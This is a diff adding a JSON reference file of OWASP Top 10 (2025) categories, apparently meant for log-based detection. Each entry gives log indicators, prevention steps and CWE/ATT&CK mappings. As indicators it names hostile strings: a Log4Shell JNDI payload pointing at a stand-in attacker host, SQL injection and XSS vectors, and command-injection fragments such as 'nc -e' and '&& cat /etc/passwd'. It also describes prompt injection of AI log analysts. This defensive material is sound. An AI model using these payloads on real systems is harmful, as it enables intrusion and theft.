@@ -1,0 +1,82 @@
+[
+  {
+    "id": "OWASP-A01-2025",
+    "source": "OWASP Top 10 (2025)",
+    "title": "A01:2025 Broken Access Control",
+    "text": "Broken access control lets users act outside their intended permissions: viewing other users' records by changing an ID (IDOR), reaching admin pages without the admin role, forced browsing to unlinked URLs, missing authorization on API methods (POST/PUT/DELETE), CORS misconfiguration, and metadata/token tampering. In the 2025 edition Server-Side Request Forgery (SSRF) is folded into this category. Log indicators: requests to /admin, /manage, /internal or /api/*/users/<other id> returning 200 for unprivileged sessions; sequential ID enumeration from one IP; URL parameters such as url=, dest=, redirect=, uri= pointing at 127.0.0.1, localhost, 169.254.169.254 (cloud metadata), metadata.google.internal, file:// or gopher://. Prevention: deny by default, enforce authorization server-side on every request, record ownership checks, disable directory listing, rate limit APIs, and for SSRF validate and allow-list outbound destinations and block link-local metadata addresses. Related CWEs: CWE-284, CWE-285, CWE-639, CWE-918.",
+    "tags": ["access-control", "idor", "ssrf", "forced-browsing"],
+    "attack": ["T1190", "T1078"]
+  },
+  {
+    "id": "OWASP-A02-2025",
+    "source": "OWASP Top 10 (2025)",
+    "title": "A02:2025 Security Misconfiguration",
+    "text": "Security misconfiguration covers insecure defaults, unnecessary features, exposed management interfaces, verbose error messages with stack traces, missing security headers, default accounts, and sensitive files left in the web root. Log indicators: requests for /.env, /.git/config, /.git/HEAD, /config.php.bak, /web.config, /server-status, /phpinfo.php, /actuator/env, /.DS_Store, /backup.zip, /wp-config.php.bak, especially from scanners. A 200 response to any of these is a high-severity exposure because it can leak credentials or source code. Prevention: a repeatable hardening process, minimal platform, block dotfiles and backup extensions at the web server, remove default credentials, turn off debug and directory listing in production, and continuously scan configuration. Related CWEs: CWE-16, CWE-538, CWE-209.",
+    "tags": ["misconfiguration", "sensitive-files", "dotfiles", "information-disclosure"],
+    "attack": ["T1595.002", "T1552.001", "T1083"]
+  },
+  {
+    "id": "OWASP-A03-2025",
+    "source": "OWASP Top 10 (2025)",
+    "title": "A03:2025 Software Supply Chain Failures",
+    "text": "Software supply chain failures expand the older 'vulnerable and outdated components' category to the whole build and dependency chain: known-vulnerable libraries, compromised packages, unsigned updates and insecure CI/CD. Exploitation of a vulnerable component often shows up in web logs as a well-known payload. Example: Log4Shell (CVE-2021-44228) payloads like ${jndi:ldap://attacker/a} in the User-Agent, X-Api-Version header or any logged field, including obfuscated forms like ${${lower:j}ndi:...}. Other examples: Spring4Shell (CVE-2022-22965) class.module.classLoader parameters, Struts OGNL %{...} expressions. Prevention: maintain an SBOM, continuously scan dependencies (OWASP Dependency-Check, Grype, pip-audit, npm audit), pin and verify package hashes, sign artifacts, and patch on known-exploited advisories (CISA KEV) first. Related CWEs: CWE-1104, CWE-1395, CWE-829.",
+    "tags": ["supply-chain", "vulnerable-components", "log4shell", "cve"],
+    "attack": ["T1190", "T1195"]
+  },
+  {
+    "id": "OWASP-A04-2025",
+    "source": "OWASP Top 10 (2025)",
+    "title": "A04:2025 Cryptographic Failures",
+    "text": "Cryptographic failures expose sensitive data through missing or weak encryption: cleartext HTTP for logins, weak TLS, hard-coded or reused keys, weak password hashing (MD5, SHA1 without salt), and secrets placed in URLs. Log indicators: credentials, session tokens, API keys or JWTs appearing in query strings (password=, token=, api_key=, access_token=) which then persist in proxy and server logs; logins over plain HTTP. Prevention: TLS everywhere with HSTS, never put secrets in URLs, use Argon2/bcrypt/scrypt for passwords, rotate keys, classify data and encrypt it at rest. Related CWEs: CWE-319, CWE-327, CWE-598.",
+    "tags": ["crypto", "secrets-in-url", "tls"],
+    "attack": ["T1552"]
+  },
+  {
+    "id": "OWASP-A05-2025",
+    "source": "OWASP Top 10 (2025)",
+    "title": "A05:2025 Injection",
+    "text": "Injection happens when untrusted input is sent to an interpreter as part of a command or query. It includes SQL injection, OS command injection, LDAP/XPath injection, template injection and cross-site scripting (XSS). SQL injection indicators: ' OR 1=1--, UNION SELECT, information_schema, SLEEP(), BENCHMARK(), WAITFOR DELAY, stacked queries, and tools like sqlmap in the User-Agent. XSS indicators: <script>, javascript:, onerror=, onload=, <svg/onload>, document.cookie in parameters. Command injection indicators: ;id, |whoami, `cmd`, $(cmd), && cat /etc/passwd, wget/curl downloads, nc -e, /bin/sh. Payloads are often URL-encoded (%27, %3Cscript%3E, %3B) and must be decoded before inspection. Prevention: parameterized queries, safe APIs, server-side allow-list validation, context-aware output encoding, Content-Security-Policy, least-privilege DB accounts, and a WAF as defense in depth. Related CWEs: CWE-89, CWE-79, CWE-77, CWE-78.",
+    "tags": ["injection", "sqli", "xss", "command-injection"],
+    "attack": ["T1190", "T1059", "T1059.004"]
+  },
+  {
+    "id": "OWASP-A06-2025",
+    "source": "OWASP Top 10 (2025)",
+    "title": "A06:2025 Insecure Design",
+    "text": "Insecure design is about missing or ineffective security controls in the design itself, not implementation bugs. Examples: no rate limiting on password reset or OTP endpoints, business-logic abuse (negative quantities, coupon replay), trust boundaries not modelled, and workflows that can be skipped. Log indicators: high-volume automated use of a business endpoint (reset, checkout, coupon), steps of a workflow called out of order. Prevention: threat modelling, secure design patterns, abuse-case tests, rate limits and resource quotas built into the design. Related CWEs: CWE-840, CWE-799, CWE-837.",
+    "tags": ["design", "business-logic", "rate-limiting"],
+    "attack": ["T1499.003"]
+  },
+  {
+    "id": "OWASP-A07-2025",
+    "source": "OWASP Top 10 (2025)",
+    "title": "A07:2025 Authentication Failures",
+    "text": "Authentication failures include permitting brute force and credential stuffing, weak or default passwords, weak recovery flows, missing MFA, and session IDs exposed or not invalidated. Log indicators: many 401/403 responses to /login, /signin, /wp-login.php, /api/auth or /oauth/token from one IP in a short window (brute force), or a few attempts each across many usernames (password spraying / credential stuffing), followed by a 200/302 success, which suggests a compromised account. Prevention: MFA, rate limiting with progressive delays, breached-password checks, generic error messages, account lockout alerts, and secure session management. Related CWEs: CWE-287, CWE-307, CWE-384.",
+    "tags": ["authentication", "brute-force", "credential-stuffing"],
+    "attack": ["T1110", "T1110.001", "T1110.003", "T1110.004", "T1078"]
+  },
+  {
+    "id": "OWASP-A08-2025",
+    "source": "OWASP Top 10 (2025)",
+    "title": "A08:2025 Software or Data Integrity Failures",
+    "text": "Integrity failures happen when code or data is trusted without verification: insecure deserialization, auto-updates without signatures, and untrusted CDN content. Log indicators: serialized Java objects (rO0AB base64 prefix, aced0005 hex) or PHP serialized strings (O:8:\"stdClass\") in parameters or cookies, and unexpected uploads to plugin or update paths. Prevention: digital signatures, integrity checks on data and code, avoid native deserialization of untrusted data, and review CI/CD pipeline changes. Related CWEs: CWE-502, CWE-345, CWE-494.",
+    "tags": ["integrity", "deserialization"],
+    "attack": ["T1190"]
+  },
+  {
+    "id": "OWASP-A09-2025",
+    "source": "OWASP Top 10 (2025)",
+    "title": "A09:2025 Security Logging and Alerting Failures",
+    "text": "Logging and alerting failures mean attacks are not detected in time: login failures and high-value transactions not logged, logs only stored locally, no alert thresholds, and log injection where attacker-controlled data is written into logs unescaped. Log injection matters for AI-assisted SOCs too: an attacker can plant text in a User-Agent or URL that later gets read by an LLM analyst (see OWASP LLM01 Prompt Injection). Prevention: log security events with enough context, encode log data, send logs to a central SIEM, set alerting thresholds, and have an incident response plan. Related CWEs: CWE-778, CWE-117, CWE-223.",
+    "tags": ["logging", "monitoring", "log-injection"],
+    "attack": ["T1562"]
+  },
+  {
+    "id": "OWASP-A10-2025",
+    "source": "OWASP Top 10 (2025)",
+    "title": "A10:2025 Mishandling of Exceptional Conditions",
+    "text": "Mishandling of exceptional conditions covers improper error handling, failing open, and leaking internals in error responses. Attackers fuzz inputs to trigger exceptions that reveal stack traces, paths, SQL errors or framework versions, or that bypass checks when the code fails open. Log indicators: a burst of HTTP 500 responses for one client in a short window, often with malformed or oversized parameters. Prevention: fail closed, centralized exception handling, generic user-facing errors with detail kept in server logs, and input size limits. Related CWEs: CWE-209, CWE-636, CWE-755.",
+    "tags": ["error-handling", "fuzzing", "fail-open"],
+    "attack": ["T1190"]
+  }
+]
